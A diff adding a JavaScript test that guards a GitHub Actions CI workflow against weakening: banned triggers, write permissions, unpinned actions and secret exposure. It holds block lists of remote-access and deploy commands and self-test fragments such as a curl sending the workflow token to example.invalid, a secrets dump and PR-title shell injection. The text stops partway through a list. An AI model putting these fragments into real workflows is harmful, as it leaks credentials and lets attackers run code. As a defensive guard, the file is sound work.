@@ -1,0 +1,642 @@
+'use strict';
+
+/**
+ * CI WORKFLOW SAFETY GUARD — Phase 1B (test-only).
+ *
+ * `.github/workflows/ci.yml` is the one file in this repository that GitHub executes on its own
+ * infrastructure, on every pull request, including pull requests from people we do not know. It is
+ * therefore the most security-sensitive file we have, and it is the easiest to weaken by accident:
+ * adding one `secrets.*` line, one `pull_request_target`, or one unpinned action changes the trust model
+ * completely while still looking like a small, reasonable diff.
+ *
+ * This guard asserts SECURITY PROPERTIES, not formatting, so the KNOWN dangerous mutations are caught even
+ * when rewritten across several lines, quoted differently, or written in flow style — the synthetic
+ * self-tests at the bottom prove that for each one Fable identified. It is a backstop, NOT a replacement
+ * for human review: a static scanner cannot recognise every command or hostname a future PR might build
+ * dynamically. Its job is to make the common, easy-to-miss weakenings fail loudly, not to be a complete
+ * malware detector.
+ *
+ * Two scanning surfaces, deliberately:
+ *
+ *   CODE          — comments stripped. Used for STRUCTURE (triggers, permissions, pinning, jobs).
+ *                   Necessary because this workflow's own comments explain why `pull_request_target`,
+ *                   secrets, and self-hosted runners are banned — so a naive raw scan would fail on the
+ *                   documentation that exists to keep us safe.
+ *
+ *   ACTIVE_LINES  — every line that is NOT a whole-line comment, kept RAW. Used for DANGEROUS COMMANDS.
+ *                   Comment-stripping alone would be exploitable here: `run: echo "#"; rsync ...` has its
+ *                   payload hidden after a `#`, and stripping would erase the rsync along with it. So the
+ *                   command scan never strips — it only skips lines that are entirely a comment.
+ *
+ * Reads files only. No network, no database, no production system, no Mission Control.
+ */
+
+const test = require('node:test');
+const assert = require('node:assert');
+const fs = require('node:fs');
+const path = require('node:path');
+
+const { REPO_ROOT } = require('./_helpers');
+
+const WORKFLOW_REL = '.github/workflows/ci.yml';
+const WORKFLOW_ABS = path.join(REPO_ROOT, WORKFLOW_REL);
+
+const RAW = fs.existsSync(WORKFLOW_ABS) ? fs.readFileSync(WORKFLOW_ABS, 'utf8') : '';
+
+/** Strip `# …` comments (whole-line and trailing). Structure only — never used for command scanning. */
+function stripComments(yaml) {
+  return yaml.replace(/(^|\s)#.*$/gm, '$1');
+}
+
+/** Lines that carry actual workflow content, kept verbatim. A whole-line comment is not content. */
+function activeLines(yaml) {
+  return yaml
+    .split(/\r?\n/)
+    .filter((l) => !/^\s*#/.test(l));
+}
+
+/** Remove one layer of surrounding single or double quotes from a YAML scalar/key. */
+function dequote(s) {
+  return String(s).trim().replace(/^(['"])([\s\S]*)\1$/, '$2').trim();
+}
+
+/**
+ * Extract the SET of trigger event names under top-level `on`, whatever the YAML surface form.
+ *
+ * This is the F1 repair. The old guard matched `^  <name>:` — so a quoted key (`"pull_request_target":`)
+ * or a flow mapping (`on: {pull_request_target: {}}`) sailed straight through the one check whose entire
+ * job is to keep dangerous triggers out. Fable proved both evasions. Triggers are a SEMANTIC property;
+ * this reads them semantically instead of by formatting.
+ *
+ * Handles: `on:` / `"on":` / `'on':`; keys unquoted, single- or double-quoted; block mappings; flow
+ * mappings `on: {a: {}, b: {}}`; a single scalar `on: push`; and a flow sequence `on: [push, pull_request]`.
+ * Returns a lower-cased Set of event names, or null if no `on` key is found.
+ */
+function extractTriggers(code) {
+  const m = code.match(/^(["']?)on\1[ \t]*:(.*)$/m);
+  if (!m) return null;
+
+  const keys = new Set();
+  const add = (raw) => {
+    const k = dequote(raw).toLowerCase();
+    if (/^[a-z_][a-z0-9_]*$/.test(k)) keys.add(k);
+  };
+
+  const inline = m[2].trim();
+
+  if (inline.startsWith('{')) {
+    // Flow mapping. Capture identifiers that sit immediately before a ':' at brace depth 1.
+    let depth = 0, token = '', capturing = false;
+    for (const ch of inline) {
+      if (ch === '{' || ch === '[') { depth++; if (depth === 1) { capturing = true; token = ''; } continue; }
+      if (ch === '}' || ch === ']') { depth--; continue; }
+      if (depth === 1) {
+        if (ch === ':') { if (capturing) add(token); capturing = false; token = ''; }
+        else if (ch === ',') { capturing = true; token = ''; }
+        else if (capturing) token += ch;
+      }
+    }
+  } else if (inline.startsWith('[')) {
+    inline.replace(/[[\]]/g, '').split(',').forEach(add);
+  } else if (inline) {
+    add(inline); // single scalar: `on: push`
+  } else {
+    // Block mapping: child keys at the first indent level under `on:`.
+    const after = code.slice(m.index + m[0].length).split(/\r?\n/);
+    let childIndent = null;
+    for (const line of after) {
+      if (line.trim() === '') continue;
+      const indent = line.match(/^[ \t]*/)[0].length;
+      if (indent === 0) break; // dedent to top level ends the block
+      if (/^[ \t]*#/.test(line)) continue;
+      if (childIndent === null) childIndent = indent;
+      if (indent !== childIndent) continue;
+      const km = line.match(/^[ \t]*(["']?)([a-z_][a-z0-9_]*)\1[ \t]*:/i);
+      if (km) add(km[2]);
+    }
+  }
+  return keys;
+}
+
+/**
+ * Find every permission grant that means WRITE, at any level, in any surface form — the F2 repair.
+ *
+ * The old detector matched only `<scope>: write`, so `permissions: write-all` (the broadest possible
+ * grant) and a job-level escalation both evaded it. Permission values are always simple scalars
+ * (read/write/none) — never nested — so a value-oriented scan is safe and small.
+ *
+ * Returns an array of human-readable offenders (e.g. `permissions: write-all`, `packages: write`).
+ */
+function writeGrants(code) {
+  const bad = [];
+  const re = /^([ \t]*)(["']?)permissions\2[ \t]*:(.*)$/gim;
+  let m;
+  while ((m = re.exec(code)) !== null) {
+    const indent = m[1].length;
+    const inline = m[3].trim();
+
+    if (/^["']?(write|write-all|read-all)["']?$/i.test(inline)) {
+      bad.push(`permissions: ${dequote(inline)}`);
+      continue;
+    }
+    if (inline.startsWith('{')) {
+      // Flow map of scope: value. Values are scalars, so split on top-level commas.
+      const inner = inline.replace(/^\{/, '').replace(/\}\s*$/, '');
+      for (const pair of inner.split(',')) {
+        const idx = pair.indexOf(':');
+        if (idx < 0) continue;
+        if (/write/i.test(dequote(pair.slice(idx + 1)))) bad.push(pair.trim());
+      }
+      continue;
+    }
+    if (inline === '') {
+      // Block map: scope lines at the first deeper indent.
+      const after = code.slice(m.index + m[0].length).split(/\r?\n/);
+      let childIndent = null;
+      for (const line of after) {
+        if (line.trim() === '') continue;
+        const ind = line.match(/^[ \t]*/)[0].length;
+        if (ind <= indent) break;
+        if (/^[ \t]*#/.test(line)) continue;
+        if (childIndent === null) childIndent = ind;
+        if (ind !== childIndent) continue;
+        const pm = line.match(/^[ \t]*(["']?)([a-z0-9_-]+)\1[ \t]*:[ \t]*(["']?)([a-z-]+)\3/i);
+        if (pm && /write/i.test(pm[4])) bad.push(`${pm[2]}: ${pm[4]}`);
+      }
+    }
+    // inline `{}` (ci-gate) or a stray scalar already handled above → no grant.
+  }
+  return bad;
+}
+
+const CODE = stripComments(RAW);
+const ACTIVE = activeLines(RAW);
+const ACTIVE_TEXT = ACTIVE.join('\n');
+
+/* ── Dangerous-pattern definitions, shared by the real scan and the synthetic self-tests ─────────── */
+
+/** Remote-access / deploy / publish tooling. Matched as COMMANDS, not as English words. */
+const DANGEROUS_COMMANDS = [
+  { name: 'ssh', re: /(^|[\s;&|(`$])ssh\s/m },
+  { name: 'scp', re: /(^|[\s;&|(`$])scp\s/m },
+  { name: 'sftp', re: /(^|[\s;&|(`$])sftp\s/m },
+  { name: 'rsync', re: /(^|[\s;&|(`$])rsync\s/m },
+  { name: 'ftp', re: /(^|[\s;&|(`$])ftp\s/m },
+  { name: 'lftp', re: /(^|[\s;&|(`$])lftp\s/m },
+  { name: 'git push', re: /(^|[\s;&|(`$])git\s+push\b/m },
+  { name: 'gh release', re: /(^|[\s;&|(`$])gh\s+release\b/m },
+  // Targeted GitHub-token abuse: `gh api` with a mutating verb writes to the repo with the workflow's own
+  // token. Read-only `gh api repos/o/r` (no -X / --method) is deliberately NOT flagged. (F6)
+  { name: 'gh api mutation', re: /(^|[\s;&|(`$])gh\s+api\b[^\n]*?(-X[ \t]*|--method[ \t]*=?)(POST|PUT|PATCH|DELETE)/mi },
+  { name: 'npm publish', re: /(^|[\s;&|(`$])npm\s+publish\b/m },
+  { name: 'docker push', re: /(^|[\s;&|(`$])docker\s+(push|login)\b/m },
+  { name: 'aws cli', re: /(^|[\s;&|(`$])aws\s/m },
+  { name: 'kubectl', re: /(^|[\s;&|(`$])kubectl\s/m },
+  { name: 'systemctl / service restart', re: /(^|[\s;&|(`$])(systemctl|service)\s/m },
+  { name: 'msiexec', re: /(^|[\s;&|(`$])msiexec\b/mi },
+  { name: 'signtool', re: /(^|[\s;&|(`$])signtool\b/mi },
+  { name: 'artifact upload action', re: /uses:\s*\S*upload-artifact/m },
+  { name: 'release/publish action', re: /uses:\s*\S*(create-release|action-gh-release|publish)/m },
+  { name: 'WiX / MSI build', re: /(^|[\s;&|(`$])(candle|light|wix)\b|build-templates\.ps1|\.wxs\b|\.msi\b/mi },
+];
+
+/** 8 West infrastructure. None of it may appear in a file GitHub executes. */
+const INFRA_REFS = [
+  { name: 'portal host', re: /support\.8westit\.com/i },
+  { name: 'Mission Control host', re: /mc\.8westit\.com/i },
+  { name: 'realtime host', re: /rt\.8westit\.com/i },
+  { name: 'any 8westit host', re: /\b[\w.-]*8westit\.com\b/i },
+  { name: 'Mission Control IP', re: /\b45\.33\.125\.99\b/ },
+  { name: 'production docroot', re: /public_html/i },
+  { name: 'milepost-rt checkout path', re: /\/opt\/milepost/i },
+  { name: 'hosting provider', re: /\b(hostgator|cpanel|linode)\b/i },
+  { name: 'RustDesk relay', re: /\b(hbbs|hbbr)\b/i },
+];
+
+/** Untrusted, attacker-authored text that must never reach a shell. */
+const UNTRUSTED_CONTEXTS = [
+  { name: 'github.event.*', re: /\$\{\{\s*github\.event\./ },
+  { name: 'github.head_ref', re: /\$\{\{\s*github\.head_ref/ },
+];
+
+/**
+ * Deliberate exposure of a secret or the auto-provided token — the F4 repair.
+ *
+ * The workflow always receives a read-only GITHUB_TOKEN; the rule is that it must not deliberately hand
+ * that token — or any secret — to a command or a custom env var. The old check saw only `${{ secrets.X }}`
+ * and missed `toJSON(secrets)` (dumps ALL secrets) and `${{ github.token }}`. These run against CODE, so a
+ * comment explaining the token model is stripped first and is not flagged.
+ */
+const SECRET_CONTEXTS = [
+  { name: '${{ secrets.NAME }}', re: /\$\{\{\s*secrets\s*\./ },
+  { name: "${{ secrets['NAME'] }}", re: /\$\{\{\s*secrets\s*\[/ },
+  { name: '${{ toJSON(secrets) }}', re: /\$\{\{\s*toJSON\s*\(\s*secrets\b/i },
+  { name: '${{ github.token }}', re: /\$\{\{\s*github\s*\.\s*token\b/ },
+  { name: "${{ github['token'] }}", re: /\$\{\{\s*github\s*\[\s*['"]token['"]\s*\]/ },
+];
+
+/**
+ * PowerShell failure suppression — the F5 repair. `set -euo pipefail` protects bash, but on the Windows
+ * job a PR could add `$ErrorActionPreference = 'SilentlyContinue'` (or `-ErrorAction SilentlyContinue`) to
+ * swallow a failing build/harness and green the job. The approved `= 'Stop'` is not matched. Focused on
+ * failure suppression only — this is not a general PowerShell malware detector.
+ */
+const PS_ERROR_SUPPRESSION = [
+  { name: "$ErrorActionPreference = SilentlyContinue/Continue/Ignore",
+    re: /\$ErrorActionPreference\s*=\s*["']?(SilentlyContinue|Continue|Ignore)["']?/i },
+  { name: "-ErrorAction / -ea SilentlyContinue/Continue/Ignore",
+    re: /-(ErrorAction|ea)\s+["']?(SilentlyContinue|Continue|Ignore)["']?/i },
+];
+
+/* ── 1. Existence ───────────────────────────────────────────────────────────────────────────────── */
+
+test('the CI workflow exists', () => {
+  assert.ok(fs.existsSync(WORKFLOW_ABS), `${WORKFLOW_REL} must exist`);
+  assert.ok(RAW.trim().length > 0, `${WORKFLOW_REL} must not be empty`);
+});
+
+/* ── 2-3. Triggers ──────────────────────────────────────────────────────────────────────────────── */
+
+const BANNED_TRIGGERS = ['pull_request_target', 'workflow_run', 'schedule', 'repository_dispatch', 'release', 'deployment', 'deployment_status'];
+
+test('only the approved triggers are configured (quote- and flow-style-insensitive)', () => {
+  const triggers = extractTriggers(CODE);
+  assert.ok(triggers, 'the workflow must declare a top-level `on` trigger set');
+
+  assert.deepEqual(
+    [...triggers].sort(), ['pull_request', 'push', 'workflow_dispatch'].sort(),
+    'The active trigger set must be exactly pull_request, push and workflow_dispatch. Found: ' +
+      [...triggers].sort().join(', ')
+  );
+
+  // `push` must be scoped to main — an unscoped push trigger would run on every branch.
+  assert.ok(
+    /push:\s*\n\s*branches:\s*\[\s*main\s*\]/.test(CODE) || /push:\s*\n\s*branches:\s*\n\s*-\s*main\s*\n/.test(CODE),
+    'the push trigger must be limited to the main branch'
+  );
+});
+
+test('no privileged or scheduled trigger is present (in any surface form)', () => {
+  const triggers = extractTriggers(CODE) || new Set();
+  const found = BANNED_TRIGGERS.filter((t) => triggers.has(t));
+  assert.deepEqual(
+    found, [],
+    'BANNED trigger(s) present: ' + found.join(', ') + '\n' +
+      'pull_request_target in particular runs with the BASE repository\'s token and secrets while checking\n' +
+      'out code a fork controls — it is the single most common way CI gets compromised. This check reads the\n' +
+      'trigger set semantically, so quoting or flow-style cannot hide a banned trigger.'
+  );
+});
+
+/* ── 4. Permissions ─────────────────────────────────────────────────────────────────────────────── */
+
+test('the workflow token is read-only and grants no write scope at any level', () => {
+  // The workflow-level grant must remain exactly `contents: read`.
+  assert.ok(
+    /^permissions:\s*\n\s+contents:\s*read\s*$/m.test(CODE),
+    'the workflow must declare top-level `permissions:` with `contents: read`'
+  );
+  // No WRITE grant anywhere — top-level or job-level, block or flow, quoted or not, including the
+  // catch-all `write-all` / `read-all`. (F2)
+  const grants = writeGrants(CODE);
+  assert.deepEqual(
+    grants, [],
+    'A write permission is granted: ' + grants.join(' | ') + '.\n' +
+      'The CI baseline must never write, at any level. `write-all` and `read-all` are also rejected —\n' +
+      'a job-level `permissions: write-all` was the exact escalation this check now closes.'
+  );
+});
+
+/* ── 5-7. Secrets, environments, runners ────────────────────────────────────────────────────────── */
+
+test('no secret or auto-provided token is deliberately exposed', () => {
+  const hits = SECRET_CONTEXTS.filter((s) => s.re.test(CODE)).map((s) => s.name);
+  assert.deepEqual(
+    hits, [],
+    'The workflow exposes a secret or the auto-provided token: ' + hits.join(', ') + '\n' +
+      'It must reference no repository/environment secret, and must not deliberately pass the read-only\n' +
+      'GITHUB_TOKEN (${{ github.token }}) or dump all secrets via toJSON(secrets) into a command or env var.'
+  );
+});
+
+test('no protected environment is configured', () => {
+  assert.ok(
+    !/^\s*environment:\s*\S/m.test(CODE),
+    'An `environment:` is configured. Environments carry secrets and deployment protection rules; this\n' +
+      'workflow deploys nothing and must not reference one.'
+  );
+});
+
+test('no self-hosted runner is used', () => {
+  assert.ok(
+    !/self-hosted/i.test(CODE),
+    'A self-hosted runner is referenced. A self-hosted runner would execute UNTRUSTED pull-request code\n' +
+      'on 8 West hardware. GitHub-hosted runners only.'
+  );
+  const runners = [...CODE.matchAll(/runs-on:\s*(.+)$/gm)].map((m) => m[1].trim());
+  assert.ok(runners.length > 0, 'at least one job must declare runs-on');
+  for (const r of runners) {
+    assert.ok(
+      /^(ubuntu|windows|macos)-[\d.]+/.test(r),
+      `runs-on "${r}" must be a fixed GitHub-hosted image label (e.g. ubuntu-24.04), not a floating or self-hosted label`
+    );
+  }
+});
+
+/* ── 8-10. Checkout and action pinning ──────────────────────────────────────────────────────────── */
+
+test('every checkout disables credential persistence', () => {
+  const checkouts = (CODE.match(/uses:\s*actions\/checkout@/g) || []).length;
+  const disabled = (CODE.match(/persist-credentials:\s*false/g) || []).length;
+  assert.ok(checkouts > 0, 'the workflow must check out the repository somewhere');
+  assert.equal(
+    disabled, checkouts,
+    `${checkouts} checkout step(s) but only ${disabled} set persist-credentials: false. A persisted token\n` +
+      'is left on disk in the workspace, where any subsequent step — including one a PR author added — can use it.'
+  );
+});
+
+test('every action is pinned to a full 40-character commit SHA', () => {
+  const uses = [...CODE.matchAll(/uses:\s*([^\s]+)/g)].map((m) => m[1]);
+  assert.ok(uses.length > 0, 'the workflow must use at least one action');
+
+  const unpinned = uses.filter((u) => !/@[0-9a-f]{40}$/.test(u));
+  assert.deepEqual(
+    unpinned, [],
+    'Action(s) not pinned to a full commit SHA: ' + unpinned.join(', ') + '\n' +
+      'A tag is mutable — whoever controls the action repo can repoint v4 at new code, which then runs\n' +
+      'with our token. A SHA cannot be moved.'
+  );
+});
+
+test('no floating action tag is used', () => {
+  const floating = [...CODE.matchAll(/uses:\s*[^\s]+@(v?\d+(\.\d+)*|main|master|latest|HEAD)\s*$/gm)].map((m) => m[0].trim());
+  assert.deepEqual(floating, [], 'Floating action ref(s): ' + floating.join(', '));
+});
+
+/* ── 11-13. No deployment, no infrastructure, no database ───────────────────────────────────────── */
+
+test('no remote-access, deployment, packaging or publishing command exists', () => {
+  const hits = DANGEROUS_COMMANDS.filter((d) => d.re.test(ACTIVE_TEXT)).map((d) => d.name);
+  assert.deepEqual(
+    hits, [],
+    'Prohibited command/action in the workflow: ' + hits.join(', ') + '\n' +
+      'CI is TEST-ONLY. It has no deployment path, builds no installer, signs nothing, and publishes nothing.'
+  );
+});
+
+test('no production, Mission Control, or 8 West infrastructure reference exists', () => {
+  const hits = INFRA_REFS.filter((d) => d.re.test(ACTIVE_TEXT)).map((d) => d.name);
+  assert.deepEqual(
+    hits, [],
+    'Infrastructure reference in the workflow: ' + hits.join(', ') + '\n' +
+      'A file GitHub executes must not name production hosts, Mission Control, or deployment paths.'
+  );
+});
+
+test('no database service container is configured', () => {
+  assert.ok(
+    !/^\s*services:\s*$/m.test(CODE),
+    'A `services:` block is configured. Phase 1B runs no database: every DB-dependent test is excluded.'
+  );
+  assert.ok(
+    !/\b(mysql|mariadb|postgres|postgresql|mongo|redis)\b\s*:\s*$/mi.test(CODE),
+    'A database service appears to be configured.'
+  );
+});
+
+/* ── 14. No error swallowing ────────────────────────────────────────────────────────────────────── */
+
+test('no mechanism turns a failing test green', () => {
+  assert.ok(!/continue-on-error/i.test(CODE), '`continue-on-error` must not be used — a failing test must fail the build');
+  assert.ok(!/\|\|\s*true\b/.test(ACTIVE_TEXT), '`|| true` must not be used — it swallows the exit code');
+  assert.ok(!/\|\|\s*exit\s+0\b/.test(ACTIVE_TEXT), '`|| exit 0` must not be used');
+  assert.ok(!/set\s+\+e\b/.test(ACTIVE_TEXT), '`set +e` must not be used');
+
+  // PowerShell failure suppression on the Windows job. `= 'Stop'` is the approved, opposite setting. (F5)
+  const ps = PS_ERROR_SUPPRESSION.filter((p) => p.re.test(ACTIVE_TEXT)).map((p) => p.name);
+  assert.deepEqual(
+    ps, [],
+    'PowerShell error suppression present: ' + ps.join(', ') + '\n' +
+      "It would swallow a failing agent build or harness. The only approved setting is $ErrorActionPreference = 'Stop'."
+  );
+});
+
+test('shells run in strict mode', () => {
+  const bashRuns = (CODE.match(/shell:\s*bash/g) || []).length;
+  const strictBash = (CODE.match(/set -euo pipefail/g) || []).length;
+  assert.ok(bashRuns > 0, 'the workflow must use bash somewhere');
+  assert.ok(
+    strictBash >= bashRuns,
+    `${bashRuns} bash step(s) but only ${strictBash} use \`set -euo pipefail\`. Without it, an unset variable\n` +
+      'or a failure mid-pipeline passes silently.'
+  );
+  const pwshRuns = (CODE.match(/shell:\s*pwsh/g) || []).length;
+  if (pwshRuns > 0) {
+    const strictPwsh = (CODE.match(/\$ErrorActionPreference\s*=\s*'Stop'/g) || []).length;
+    assert.ok(
+      strictPwsh >= pwshRuns,
+      `${pwshRuns} pwsh step(s) but only ${strictPwsh} set $ErrorActionPreference = 'Stop'`
+    );
+  }
+});
+
+/* ── 15-18. Jobs, gate, and the commands they must actually run ─────────────────────────────────── */
+
+test('the four substantive jobs exist', () => {
+  for (const job of ['repo-guards', 'realtime-backend', 'php-lint', 'agent-windows']) {
+    assert.ok(new RegExp(`^\\s{2}${job}:\\s*$`, 'm').test(CODE), `job "${job}" must exist`);
+  }
+});
+
+test('ci-gate exists, depends on every substantive job, and cannot be bypassed by a skip', () => {
+  assert.ok(/^\s{2}ci-gate:\s*$/m.test(CODE), 'the ci-gate job must exist');
+
+  const needs = CODE.match(/ci-gate:[\s\S]*?needs:\s*\[([^\]]+)\]/);
+  assert.ok(needs, 'ci-gate must declare `needs:`');
+  const list = needs[1].split(',').map((s) => s.trim()).sort();
+  assert.deepEqual(
+    list, ['agent-windows', 'php-lint', 'realtime-backend', 'repo-guards'],
+    'ci-gate must depend on ALL four substantive jobs. Found: ' + list.join(', ')
+  );
+
+  // always() is what stops a skipped/cancelled dependency from silently presenting as green.
+  assert.ok(
+    /ci-gate:[\s\S]*?if:\s*\$\{\{\s*always\(\)\s*\}\}/.test(CODE),
+    'ci-gate must use `if: ${{ always() }}` so it still runs — and fails — when a dependency is skipped or cancelled'
+  );
+  assert.ok(
+    /ci-gate:[\s\S]*?permissions:\s*\{\}/.test(CODE),
+    'ci-gate must hold no permissions'
+  );
+  assert.ok(
+    !/ci-gate:[\s\S]*?uses:\s*actions\/checkout/.test(CODE),
+    'ci-gate must not check out the repository'
+  );
+  // It must actually compare against "success" — not merely depend on the jobs.
+  assert.ok(
+    /ci-gate:[\s\S]*?"success"|ci-gate:[\s\S]*?'success'|ci-gate:[\s\S]*?=\s*success/.test(CODE),
+    'ci-gate must explicitly require each dependency to have concluded `success`'
+  );
+});
+
+test('the required test commands are actually present', () => {
+  const REQUIRED = [
+    ['repository guards', /node --test "tests\/repo\/\*\.test\.js"/],
+    ['locked, script-free install', /npm ci --ignore-scripts/],
+    ['real-time backend tests', /npm test/],
+    ['PHP syntax lint', /php -l/],
+    ['tracked-file enumeration via git', /git ls-files/],
+    ['agent Release build', /dotnet build agent\/EightWestAgent\/EightWestAgent\.csproj -c Release/],
+    ['assertion harness', /EightWestAgent\.Tests\.exe/],
+    ['all 95 assertions', /ALL 95 ASSERTIONS PASSED/],
+  ];
+  const missing = REQUIRED.filter(([, re]) => !re.test(CODE)).map(([n]) => n);
+  assert.deepEqual(missing, [], 'Required CI command(s) missing: ' + missing.join(', '));
+});
+
+/* ── 19. Untrusted input must never reach a shell ───────────────────────────────────────────────── */
+
+test('no untrusted pull-request text is interpolated anywhere', () => {
+  const hits = UNTRUSTED_CONTEXTS.filter((d) => d.re.test(CODE)).map((d) => d.name);
+  assert.deepEqual(
+    hits, [],
+    'Untrusted context interpolated: ' + hits.join(', ') + '\n' +
+      'A PR title/body/branch name is attacker-authored. Interpolated into a `run:` block it is shell\n' +
+      'injection with the runner\'s privileges. If such a value is ever genuinely needed, pass it through\n' +
+      '`env:` and quote it — never inline it into the script body.'
+  );
+});
+
+/* ── 20. GUARD SELF-TESTS ───────────────────────────────────────────────────────────────────────
+ *
+ * A guard nobody has attacked is a guess. These run every fragment through the ACTUAL detectors (not a
+ * copy of them), so they prove the real guard's behaviour — a fragment "caught" here would fail one of
+ * the real tests above. They cover the security-review evasions (F1, F2, F4, F5, F6) directly, in every
+ * surface form, and confirm the guard stays quiet on the safe constructs this workflow itself uses.
+ * ─────────────────────────────────────────────────────────────────────────────────────────────── */
+
+/** Run a YAML fragment through the real detectors. Returns the list of properties that fired. */
+function realDetectors(yaml) {
+  const code = stripComments(yaml);
+  const active = activeLines(yaml).join('\n');
+  const triggers = extractTriggers(code) || new Set();
+  const out = [];
+  if ([...triggers].some((t) => BANNED_TRIGGERS.includes(t))) out.push('banned-trigger');
+  if (writeGrants(code).length) out.push('write-grant');
+  if (SECRET_CONTEXTS.some((s) => s.re.test(code))) out.push('secret-exposure');
+  if (/self-hosted/i.test(code)) out.push('self-hosted');
+  const uses = [...code.matchAll(/uses:\s*([^\s]+)/g)].map((m) => m[1]);
+  if (uses.length && uses.some((u) => !/@[0-9a-f]{40}$/.test(u))) out.push('unpinned-action');
+  if (DANGEROUS_COMMANDS.some((d) => d.re.test(active))) out.push('dangerous-command');
+  if (INFRA_REFS.some((d) => d.re.test(active))) out.push('infra-ref');
+  if (UNTRUSTED_CONTEXTS.some((d) => d.re.test(code))) out.push('untrusted-context');
+  if (/^\s*environment:\s*\S/m.test(code)) out.push('environment');
+  if (/^\s*services:\s*$/m.test(code)) out.push('service');
+  if (/continue-on-error/i.test(code) || /\|\|\s*true\b/.test(active) || /set\s+\+e\b/.test(active) ||
+      PS_ERROR_SUPPRESSION.some((p) => p.re.test(active))) out.push('error-swallow');
+  return out;
+}
+
+test('guard self-test: dangerous fragments are caught however they are written', () => {
+  const MUST_CATCH = [
+    // ── F1: banned triggers in every surface form ──
+    ['pull_request_target block-style', 'on:\n  pull_request_target:\n  push:\n'],
+    ['pull_request_target with a value', 'on:\n\n  pull_request_target:\n    types:\n      - opened\n'],
+    ['double-quoted "pull_request_target"', 'on:\n  pull_request:\n  "pull_request_target":\n    types: [opened]\n  push:\n  workflow_dispatch:\n'],
+    ["single-quoted 'pull_request_target'", "on:\n  pull_request:\n  'pull_request_target': {}\n  push:\n  workflow_dispatch:\n"],
+    ['flow-style pull_request_target', 'on: {pull_request: {}, pull_request_target: {types: [opened]}}\n'],
+    ['quoted schedule', 'on:\n  pull_request:\n  "schedule":\n    - cron: "0 0 * * *"\n'],
+    ['flow-style workflow_run', 'on: {workflow_run: {workflows: [x]}}\n'],
+    // ── F2: write grants in every surface form ──
+    ['top-level permissions: write-all', 'permissions: write-all\n'],
+    ['job-level permissions: write-all', 'jobs:\n  evil:\n    runs-on: ubuntu-24.04\n    permissions: write-all\n'],
+    ['flow-style {contents: write}', 'permissions: {contents: write}\n'],
+    ['quoted "id-token": "write"', 'permissions:\n  "id-token": "write"\n'],
+    ['job-level packages: write', 'jobs:\n  x:\n    permissions:\n      packages: write\n'],
+    ['permissions: read-all', 'permissions: read-all\n'],
+    // ── F4: secret / token exposure ──
+    ['github.token in env', 'jobs:\n  x:\n    steps:\n      - run: echo "$T"\n        env:\n          T: ${{ github.token }}\n'],
+    ['github.token in a curl', 'jobs:\n  x:\n    steps:\n      - run: curl "https://example.invalid/?token=${{ github.token }}"\n'],
+    ['toJSON(secrets)', 'jobs:\n  x:\n    steps:\n      - run: echo ${{ toJSON(secrets) }}\n'],
+    ["secrets['NAME'] bracket form", "jobs:\n  x:\n    steps:\n      - run: echo ${{ secrets['DEPLOY'] }}\n"],
+    ["github['token'] bracket form", "jobs:\n  x:\n    steps:\n      - run: echo ${{ github['token'] }}\n"],
+    ['secrets.NAME dotted, odd spacing', 'env:\n  T: ${{     secrets.MY_TOKEN }}\n'],
+    // ── F5: PowerShell failure suppression ──
+    ["$ErrorActionPreference = 'SilentlyContinue'", "jobs:\n  x:\n    steps:\n      - shell: pwsh\n        run: $ErrorActionPreference = 'SilentlyContinue'; dotnet build\n"],
+    ['$ErrorActionPreference = "Continue"', 'jobs:\n  x:\n    steps:\n      - run: $ErrorActionPreference = "Continue"\n'],
+    ['-ErrorAction SilentlyContinue', 'jobs:\n  x:\n    steps:\n      - run: dotnet build -ErrorAction SilentlyContinue\n'],
+    ['-ea Continue', 'jobs:\n  x:\n    steps:\n      - run: Do-Thing -ea Continue\n'],
+    // ── F6: gh api mutations ──
+    ['gh api -X POST', 'jobs:\n  x:\n    steps:\n      - run: gh api -X POST repos/o/r/issues\n'],
+    ['gh api --method DELETE', 'jobs:\n  x:\n    steps:\n      - run: gh api --method DELETE repos/o/r/x\n'],
+    // ── original coverage retained ──
+    ['self-hosted (list form)', 'jobs:\n  x:\n    runs-on: [self-hosted, linux]\n'],
+    ['unpinned action @v4', '    steps:\n      - uses: actions/checkout@v4\n'],
+    ['action pinned to a branch', '    steps:\n      - uses: some/action@main\n'],
+    ['continue-on-error', '    steps:\n      - run: npm test\n        continue-on-error: true\n'],
+    ['|| true', '    steps:\n      - run: npm test || true\n'],
+    ['rsync hidden behind an inline #', '    steps:\n      - run: echo "#"; rsync -az ./ user@host:/var/www\n'],
+    ['ssh deploy across lines', '    steps:\n      - run: |\n          set -e\n          ssh deploy@host "systemctl restart milepost"\n'],
+    ['MSI build', '    steps:\n      - run: ./agent/build-templates.ps1\n'],
+    ['artifact upload action', '    steps:\n      - uses: actions/upload-artifact@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n'],
+    ['production host', '    steps:\n      - run: curl https://support.8westit.com/api/health\n'],
+    ['Mission Control IP', '    steps:\n      - run: nc -z 45.33.125.99 443\n'],
+    ['database service', '    services:\n      db:\n        image: mysql:8\n'],
+    ['shell injection via PR title', '    steps:\n      - run: echo "${{ github.event.pull_request.title }}"\n'],
+    ['shell injection via head_ref', '    steps:\n      - run: git checkout ${{ github.head_ref }}\n'],
+    ['protected environment', '  deploy:\n    environment: production\n'],
+  ];
+
+  const missed = MUST_CATCH.filter(([, yaml]) => realDetectors(yaml).length === 0).map(([n]) => n);
+  assert.deepEqual(
+    missed, [],
+    'The CI guard FAILED to catch these dangerous fragments, so the workflow could be weakened without any\n' +
+      'test failing:\n  ' + missed.join('\n  ')
+  );
+});
+
+test('guard self-test: safe constructs are not falsely flagged', () => {
+  const MUST_IGNORE = [
+    // The real workflow's own comments name every banned thing. If these tripped the guard it would be
+    // unusable and someone would delete it — the exact failure it exists to prevent.
+    ['comment: why pull_request_target is banned', '# pull_request_target: is BANNED because it exposes secrets to forks.\non:\n  pull_request:\n  push:\n  workflow_dispatch:\n'],
+    ['comment: mentioning secrets', '# Never reference ${{ secrets.ANYTHING }} or ${{ github.token }} here.\npermissions:\n  contents: read\n'],
+    ['comment: mentioning self-hosted', '# A self-hosted runner would run untrusted PR code on our hardware.\njobs:\n  x:\n    runs-on: ubuntu-24.04\n'],
+    ['comment: ssh / rsync / gh api', '# This workflow performs no ssh, scp, rsync, or gh api writes.\n    steps:\n      - run: npm test\n'],
+    ['comment: naming the production host', '# CI never contacts support.8westit.com.\n    steps:\n      - run: npm test\n'],
+    ['release-tag comment beside a SHA pin', '    steps:\n      - uses: actions/checkout@9c091bb21b7c1c1d1991bb908d89e4e9dddfe3e0 # v7.0.0\n'],
